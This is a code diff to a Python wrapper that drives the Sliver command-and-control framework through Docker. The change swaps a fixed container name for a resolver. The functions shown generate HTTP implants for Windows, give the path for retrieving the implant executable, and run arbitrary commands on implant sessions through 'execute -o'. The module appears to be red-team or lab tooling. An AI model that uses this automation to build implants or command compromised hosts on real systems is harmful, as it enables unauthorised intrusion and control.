@@ -1,6 +1,6 @@
 """Drive Sliver headlessly (v1.7.7).
 
-Two mechanisms, both verified live against c2stack-sliver-1:
+Two mechanisms, both verified live against the Sliver container:
 
 1. `sliver-client console --rc <file>` runs console commands
    non-interactively and prints the result. (Piped stdin does NOT work - the
@@ -35,11 +35,15 @@ import tempfile
 from typing import Any
 
 try:
-    from .c2backends import BackendError
+    from .c2backends import BackendError, resolve_container
 except ImportError:
-    from c2backends import BackendError
+    from c2backends import BackendError, resolve_container
 
-SLIVER_CONTAINER = os.environ.get("SLIVER_CONTAINER", "c2stack-sliver-1")
+SLIVER_CONTAINER = os.environ.get("SLIVER_CONTAINER", "")
+
+
+def _container() -> str:
+    return SLIVER_CONTAINER or resolve_container("sliver")
 # Matches CSI / OSC escape sequences the console emits for its banner/colours,
 # plus the grpc spinner lines ("| Connecting to ...").
 ANSI = re.compile(r"\x1b\[[0-9;?]*[a-zA-Z]|\x1b\][^\x07]*\x07|\x1b[=>]|\x1b[27]K")
@@ -66,16 +70,17 @@ def _clean(raw: bytes) -> str:
 
 def run_rc(commands: list[str], timeout: int = 90) -> str:
     """Run console commands via an rc file. The `exit` line is appended."""
+    container = _container()
     body = "".join(f"{c}\n" for c in commands) + "exit\n"
     with tempfile.NamedTemporaryFile("w", suffix=".rc", delete=False) as f:
         f.write(body)
         local = f.name
     remote = "/tmp/portal-%d.rc" % os.getpid()
     try:
-        subprocess.run([_docker(), "cp", local, f"{SLIVER_CONTAINER}:{remote}"],
+        subprocess.run([_docker(), "cp", local, f"{container}:{remote}"],
                        capture_output=True, timeout=30, check=True)
         done = subprocess.run(
-            [_docker(), "exec", SLIVER_CONTAINER,
+            [_docker(), "exec", container,
              "timeout", str(timeout), "sliver-client", "console",
              "--rc", remote],
             capture_output=True, timeout=timeout + 30, check=False)
@@ -88,7 +93,7 @@ def run_rc(commands: list[str], timeout: int = 90) -> str:
             os.unlink(local)
         except OSError:
             pass
-        subprocess.run([_docker(), "exec", SLIVER_CONTAINER, "rm", "-f", remote],
+        subprocess.run([_docker(), "exec", container, "rm", "-f", remote],
                        capture_output=True, timeout=30)
     out = _clean(done.stdout)
     # In --rc mode there is no interactive banner; what proves the console ran
@@ -214,8 +219,9 @@ def task(session_id: str, command: str, timeout: int = 150) -> dict[str, Any]:
         raise BackendError(f"could not parse command: {exc}") from exc
     if not argv:
         raise BackendError("empty command")
+    container = _container()
     done = subprocess.run(
-        [_docker(), "exec", SLIVER_CONTAINER,
+        [_docker(), "exec", container,
          "timeout", str(timeout), "sliver-client", "implant",
          "--use", session_id, "execute", "-o", *argv],
         capture_output=True, timeout=timeout + 30, check=False)
@@ -302,7 +308,8 @@ def generate(kind: str, c2_url: str, target_os: str = "windows",
     # any stale file first — e.g. from a previous run's 0700 root-owned
     # artifact. Without this the "Implant saved to" marker never appears
     # and the operator would carry on with a stale implant.
-    subprocess.run([_docker(), "exec", SLIVER_CONTAINER, "rm", "-f", save],
+    container = _container()
+    subprocess.run([_docker(), "exec", container, "rm", "-f", save],
                    capture_output=True, timeout=30, check=False)
     out = run_rc(
         [f"generate {word}--http {c2_url} --os {target_os} "
@@ -312,5 +319,5 @@ def generate(kind: str, c2_url: str, target_os: str = "windows",
         raise BackendError(f"sliver generate failed: {out[-500:]}")
     return {"ok": True, "backend": "sliver", "kind": kind,
             "container_path": save,
-            "retrieve": f"docker cp {SLIVER_CONTAINER}:{save} ./sliver-{kind}.exe",
+            "retrieve": f"docker cp {container}:{save} ./sliver-{kind}.exe",
             "log": out[-1500:]}
